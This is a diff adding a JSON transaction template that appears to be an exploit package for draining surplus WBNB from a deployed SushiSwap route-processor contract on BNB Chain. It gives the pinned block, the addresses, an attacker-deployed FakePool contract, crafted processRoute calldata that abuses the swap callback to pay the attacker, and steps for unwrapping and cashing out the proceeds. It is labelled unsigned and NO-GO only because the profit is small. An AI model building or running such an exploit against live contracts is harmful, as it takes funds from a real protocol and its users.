@@ -1,0 +1,49 @@
+{
+  "package": "EX-238-sushiswap-agg-bsc-stale-reserve-sweep",
+  "verdict": "NO-GO",
+  "warning": "UNSIGNED TEMPLATE ONLY. No key, nonce, signature or gas fields. No tx signed/broadcast. Live max gross is 0.00048774061061031 WBNB (~$0.2223); net after gas ~$0.21 on BSC and negative after an ETH<->BSC bridge. Use broadcast/run.sh --dry-run for canonical local fork simulation.",
+  "chainId": 56,
+  "pinnedBlock": 142278764,
+  "pinnedBlockHash": "0xe3843b8bc8c98da240fababc7e06133f4ceb6fcaabbb1eb95b3c8b1f7de0881d",
+  "addresses": {
+    "RP12": "0xB36599414542F6630d411485d968f25592cA9091",
+    "WBNB": "0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c"
+  },
+  "expectedGapWei": "487740640610310",
+  "transactions": [
+    {
+      "step": 1,
+      "to": null,
+      "function": "deploy FakePool(address WBNB, address sink, uint256 req)",
+      "value": "0",
+      "note": "Use broadcast/script/Exploit.s.sol (DRY_RUN=0) to compile/deploy FakePool; req = live RP12 WBNB balance - reserve = 487740640610310 at pin. Sink = signer address."
+    },
+    {
+      "step": 2,
+      "to": "0xB36599414542F6630d411485d968f25592cA9091",
+      "function": "processRoute(address tokenIn,uint256 amountIn,address tokenOut,uint256 amountOutMin,address to,bytes route,uint16,uint32)",
+      "selector": "0x01a8a270",
+      "args": [
+        "0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c",
+        "0",
+        "0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c",
+        "0",
+        "<SIGNER_ADDRESS>",
+        "0x010000000000000104bb4cdb9cbd36b01bd1cbaebf2de08d9173bc095c01<FAKE_POOL_ADDRESS>00<SIGNER_ADDRESS>00000000000000",
+        "0",
+        "0"
+      ],
+      "value": "0",
+      "note": "Route frame: version=1, uint40=0, poolNumber=1, cmd=4, token=WBNB, poolType=1, pool=FakePool, dir=0, recipient=signer, roundingReserve=0, trailing uint48=0. FakePool.swap calls RP12.uniswapV3SwapCallback(gap,0,data); RP12 transfers gap WBNB to FakePool, which forwards to signer. Caller supplies zero WBNB input."
+    },
+    {
+      "step": 3,
+      "to": "0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c",
+      "function": "withdraw(uint256 wad)",
+      "selector": "0x2e1a7d4d",
+      "args": ["487740640610310"],
+      "value": "0",
+      "note": "Optional: unwrap received WBNB to native BNB (approx 50,000 gas). Then optionally swap BNB->USDT on Pancake V2 pair 0x16b9a82891338f9bA80E2D6970FddA79D1eb0daE if exiting to stable."
+    }
+  ]
+}
